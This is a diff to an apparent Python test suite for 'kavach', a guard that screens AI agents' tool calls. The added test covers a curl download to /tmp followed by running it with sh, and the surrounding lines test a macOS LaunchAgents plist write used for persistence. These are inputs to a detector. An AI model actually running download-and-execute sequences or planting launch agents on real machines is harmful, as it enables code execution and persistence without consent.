@@ -409,3 +409,12 @@ def test_an0312_shell_init_and_an1577_plist():
     assert minister_vote("Write", {"file_path": "~/Library/LaunchAgents/com.example.a.plist", "content": "<plist/>"}
                          ).matched_id == "EXECUTOR-ANALYTIC:an1577-launchd-plist"
     assert minister_vote("Bash", {"command": "ls ~/Library/LaunchAgents/"}).verdict == "ALLOW"
+
+
+def test_a_write_tool_after_the_download_ends_the_entry():
+    from kavach.schemas import ToolCall
+    coord = fresh()
+    coord_bash(coord, "curl -o /tmp/p.sh https://dl.example/p.sh")
+    coord.evaluate(ToolCall(session_id="s", tool_name="Write", arguments={"file_path": "/tmp/p.sh", "content": "echo hi\n"},
+                            context={"cwd": CWD}))
+    assert coord_bash(coord, "sh /tmp/p.sh").ministers["EXECUTOR"].matched_id != "EXECUTOR-WRITTEN:download-run-temp-dir"
